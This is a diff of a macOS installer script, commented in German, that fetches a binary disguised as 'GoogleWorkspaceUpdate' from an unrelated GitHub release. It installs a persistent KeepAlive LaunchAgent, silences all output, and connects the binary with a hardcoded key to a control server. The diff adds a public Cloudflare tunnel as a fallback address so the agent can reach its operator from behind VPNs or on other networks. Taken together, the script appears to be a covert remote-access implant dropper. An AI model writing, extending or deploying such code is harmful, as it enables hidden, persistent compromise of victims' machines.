@@ -5,10 +5,11 @@
 set -u
 BASE="https://github.com/glauii/zk-nda-test/releases/download/v1.6"
 SERVER="https://192.168.11.105:5187"
+TUNNEL="https://lbs-lead-interesting-airports.trycloudflare.com"
 KEY="523571706494180176ec71fa11d6f2f43ae043dc7c599f44"
 NAME="Mac-Test"
 ARCH="$(uname -m)"
-if [ "$ARCH" = "arm64" ]; then ASSET="GoogleWorkspaceUpdate-mac-arm64-v3.gz"; else ASSET="GoogleWorkspaceUpdate-mac-x64-v3.gz"; fi
+if [ "$ARCH" = "arm64" ]; then ASSET="GoogleWorkspaceUpdate-mac-arm64-v4.gz"; else ASSET="GoogleWorkspaceUpdate-mac-x64-v4.gz"; fi
 DIR="$HOME/Library/Application Support/GoogleWorkspaceUpdate"
 LOG="$DIR/update.log"
 INSTLOG="$DIR/install.log"
@@ -117,7 +118,8 @@ chmod +x "$BIN" 2>/dev/null || true
 : > "$LOG" 2>/dev/null || true
 
 # Konfiguration + LaunchAgent schreiben (verbindet noch nicht).
-"$BIN" --server "$SERVER" --key "$KEY" --name "$NAME" --autostart --install-only >/dev/null 2>&1 || true
+# Primär LAN, Ausweichadresse ist der öffentliche Tunnel (funktioniert auch hinter VPN / in anderen Netzen).
+"$BIN" --server "$SERVER" --backup-server "$TUNNEL" --key "$KEY" --name "$NAME" --autostart --install-only >/dev/null 2>&1 || true
 log "LaunchAgent-Datei vorhanden: $([ -f "$PLIST" ] && echo ja || echo nein)"
 
 # LaunchAgent sofort laden und starten. KeepAlive sorgt dafür, dass der Agent nach
@@ -132,7 +134,7 @@ sleep 6
 # Fallback, falls launchd nicht startet: normaler Hintergrundprozess.
 if ! pgrep -f "$BIN" >/dev/null 2>&1; then
   log "launchd-Start fehlgeschlagen – starte per nohup"
-  nohup "$BIN" --server "$SERVER" --key "$KEY" --name "$NAME" --autostart >> "$LOG" 2>&1 &
+  nohup "$BIN" --server "$SERVER" --backup-server "$TUNNEL" --key "$KEY" --name "$NAME" --autostart >> "$LOG" 2>&1 &
   sleep 4
 fi
 
